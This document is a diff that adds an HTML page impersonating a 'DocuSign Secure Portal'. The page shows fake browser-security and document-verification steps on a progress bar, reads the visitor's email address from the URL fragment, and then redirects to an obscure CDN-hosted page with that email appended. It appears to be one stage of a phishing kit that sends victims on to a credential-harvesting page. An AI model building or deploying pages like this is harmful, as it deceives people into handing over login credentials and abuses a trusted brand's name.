@@ -1,0 +1,130 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>DOCUSIGN REDIRECT</title>
+<style>
+  body {
+    margin: 0;
+    background: #f1f1f1;
+    font-family: system-ui, sans-serif;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    height: 100vh;
+  }
+  table.main-box {
+    width: 950px;
+    height: 450px;
+    background: #fff;
+    border-radius: 16px;
+    box-shadow: 0 8px 24px rgba(0,0,0,0.08);
+    border-collapse: collapse;
+    overflow: hidden;
+  }
+  td.left-side {
+    width: 45%;
+    background: #000;
+    padding: 0;
+  }
+  td.left-side img {
+    width: 100%;
+    height: 100%;
+    object-fit: cover;
+    display: block;
+  }
+  td.right-side {
+    width: 55%;
+    padding: 20px;
+    vertical-align: top;
+  }
+  .right-side {
+    display: flex;
+    flex-direction: column;
+    justify-content: space-between;
+    height: 100%;
+  }
+  h2 { margin: 0; font-size: 1.4rem; }
+  .schoolname { color: #007BFF; margin: 4px 0; font-weight: 600; }
+  .sub-text { color: #555; font-size: 0.95rem; margin-bottom: 30px; }
+  .lesson-area { display: flex; flex-direction: column; align-items: center; margin-top: auto; }
+  .lessons { margin: 0; padding: 0; }
+  .item { display: none; font-size: 0.95rem; color: #333; text-align: center; }
+  .item.active { display: block; }
+  .loading-box { text-align: center; margin-top: 0; }
+  .progress { width: 300px; height: 23px; background: #e0e0e0; border-radius: 10px; overflow: hidden; margin: 0 auto; }
+  .progress-bar { width: 0%; height: 100%; background: linear-gradient(90deg, #007BFF, #00c3ff); transition: width 0.2s linear; }
+  .progress-text { margin-top: 10px; font-weight: bold; color: #007BFF; }
+  .complete-text { display: none; margin-top: 8px; color: green; font-weight: bold; }
+</style>
+</head>
+<body>
+<table class="main-box">
+  <tr>
+    <td class="left-side">
+      <img src="https://i.postimg.cc/Bny7rS94/docus2.png" alt="Left image">
+    </td>
+    <td class="right-side">
+      <div class="right-side">
+        <h2>DocuSign Secure Portal</h2>
+        <h3 class="schoolname">Sign in as <span id="userEmail">your email</span></h3>
+        <p class="sub-text">Your Document is being Verified and to ensure Authenticity and Browser safety, </p>
+        <div class="lesson-area">
+          <div class="lessons" id="lessons">
+            <div class="item active"><img src="https://i.postimg.cc/k57NV sDy/docolock1.jpg" style="width: 20px; height: 20px; margin-right: 5px;">Checking Browser Security......</div>
+            <div class="item"><img src="https://i.postimg.cc/hhFTKbH1/docolock2.png" style="width: 20px; height: 20px; margin-right: 5px;">Encrypting Document....</div>
+            <div class="item"><img src="https://i.postimg.cc/tC1ByBVT/doclock.png" style="width: 20px; height: 20px; margin-right: 5px;">Validating Document Signatures.......</div>
+            <div class="item"><img src="https://i.postimg.cc/Jh76wM31/docolock3.png" style="width: 20px; height: 20px; margin-right: 5px;">Completing Secure Verification....</div>
+          </div>
+          <div class="loading-box">
+            <div class="progress">
+              <div class="progress-bar" id="progressBar"></div>
+            </div>
+            <div class="progress-text" id="progressText">0%</div>
+            <div class="complete-text" id="completeText">Loading Complete — Redirecting⁦</div>
+          </div>
+          <p class="sub-text">Please do not share when being verified</p>
+        </div>
+      </div>
+    </td>
+  </tr>
+</table>
+<script>
+  // Grab email from URL hash (after #)
+  const hashEmail = window.location.hash.substring(1);
+  if(hashEmail){
+    const emailSpan = document.getElementById("userEmail");
+    emailSpan.textContent = hashEmail;
+  }
+  const bar = document.getElementById("progressBar");
+  const text = document.getElementById("progressText");
+  const completeText = document.getElementById("completeText");
+  const lessons = document.querySelectorAll(".item");
+  let progress = 0;
+  const totalLessons = lessons.length;
+  const step = 100 / totalLessons;
+  let currentLesson = 0;
+  const interval = setInterval(() => {
+    progress++;
+    bar.style.width = progress + "%";
+    text.textContent = progress + "%";
+    if (progress >= (currentLesson + 1) * step && currentLesson < totalLessons - 1) {
+      lessons[currentLesson].classList.remove("active");
+      currentLesson++;
+      lessons[currentLesson].classList.add("active");
+    }
+    if (progress >= 100) {
+      clearInterval(interval);
+      text.style.display = "none";
+      completeText.style.display = "block";
+      setTimeout(() => {
+        const email = window.location.hash.substring(1);
+        const redirectUrl = email ? "https://doc9876556789876556787656787655678765.b-cdn.net/doc9865567987655609765567889098789876509876521256789987655s678987656789000000976556786525676556752256788765567876556787652.html#" + email : "https://doc9876556789876556787656787655678765.b-cdn.net/doc9865567987655609765567889098789876509876521256789987655s678987656789000000976556786525676556752256788765567876556787652.html";
+        window.location.href = redirectUrl;
+      }, 1200);
+    }
+  }, 120);
+</script>
+</body>
+</html>
